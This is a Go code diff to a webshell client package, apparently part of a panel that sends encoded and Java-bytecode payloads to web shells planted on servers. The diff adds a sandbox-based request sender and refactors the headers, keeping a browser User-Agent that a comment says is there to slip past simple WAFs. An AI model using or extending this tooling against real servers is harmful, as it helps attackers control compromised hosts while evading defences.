@@ -5,6 +5,7 @@ package webshell
 
 import (
 	"bytes"
+	"context"
 	"crypto/tls"
 	"encoding/base64"
 	"fmt"
@@ -160,6 +161,12 @@ type Client struct {
 	//   "java"      Java 动态载荷，只发字节码 + op + 参数，由 JSP 载体 defineClass。
 	// 仅当目标端部署的是 Java 动态载体时才该设 java，否则服务端拿到的是它解释不了的二进制。
 	Carrier string
+	// Ctx 可选上下文：SandboxSender 执行时使用（nil → context.Background()）。
+	Ctx context.Context
+	// SandboxSender performs the HTTP POST from inside the task sandbox
+	// (ARTEX_SANDBOX=required) instead of from this process: the panel host
+	// has no route to the target there. nil keeps the direct in-process send.
+	SandboxSender func(ctx context.Context, targetURL string, headers map[string]string, body []byte, timeout time.Duration, limit int64) (status int, respHeaders map[string]string, respBody []byte, err error)
 }
 
 // useJavaCarrier 是否走 Java 动态载荷投递。
@@ -206,11 +213,44 @@ func (c *Client) exchange(plain []byte, limit int64) ([]byte, error) {
 	return dec, nil
 }
 
+// requestHeaders builds the fixed browser-like headers plus Content-Type and
+// ExtraHeaders, for both the direct send and the sandbox sender paths.
+func (c *Client) requestHeaders() map[string]string {
+	h := map[string]string{
+		// 正常浏览器 UA，避免被简单 WAF 拦
+		"User-Agent":      "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+		"Accept":          "*/*",
+		"Accept-Language": "en-US,en;q=0.9",
+	}
+	if enc, e := GetEncoder(c.Encoder); e == nil {
+		if ct := enc.ContentType(); ct != "" {
+			h["Content-Type"] = ct
+		}
+	}
+	for k, v := range c.ExtraHeaders {
+		if k != "" && v != "" {
+			h[k] = v
+		}
+	}
+	return h
+}
+
 // send POST 原始字节并读回响应体。
 func (c *Client) send(body []byte, limit int64) ([]byte, error) {
 	timeout := c.Timeout
 	if timeout <= 0 {
 		timeout = 30 * time.Second
+	}
+	if c.SandboxSender != nil {
+		ctx := c.Ctx
+		if ctx == nil {
+			ctx = context.Background()
+		}
+		_, _, respBody, err := c.SandboxSender(ctx, c.URL, c.requestHeaders(), body, timeout, limit)
+		if err != nil {
+			return nil, fmt.Errorf("sandbox request failed: %w", err)
+		}
+		return respBody, nil
 	}
 	tr := &http.Transport{}
 	if c.Proxy != "" {
@@ -226,19 +266,8 @@ func (c *Client) send(body []byte, limit int64) ([]byte, error) {
 	if err != nil {
 		return nil, err
 	}
-	// 正常浏览器 UA，避免被简单 WAF 拦
-	req.Header.Set("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36")
-	req.Header.Set("Accept", "*/*")
-	req.Header.Set("Accept-Language", "en-US,en;q=0.9")
-	if enc, e := GetEncoder(c.Encoder); e == nil {
-		if ct := enc.ContentType(); ct != "" {
-			req.Header.Set("Content-Type", ct)
-		}
-	}
-	for k, v := range c.ExtraHeaders {
-		if k != "" && v != "" {
-			req.Header.Set(k, v)
-		}
+	for k, v := range c.requestHeaders() {
+		req.Header.Set(k, v)
 	}
 	resp, err := cli.Do(req)
 	if err != nil {
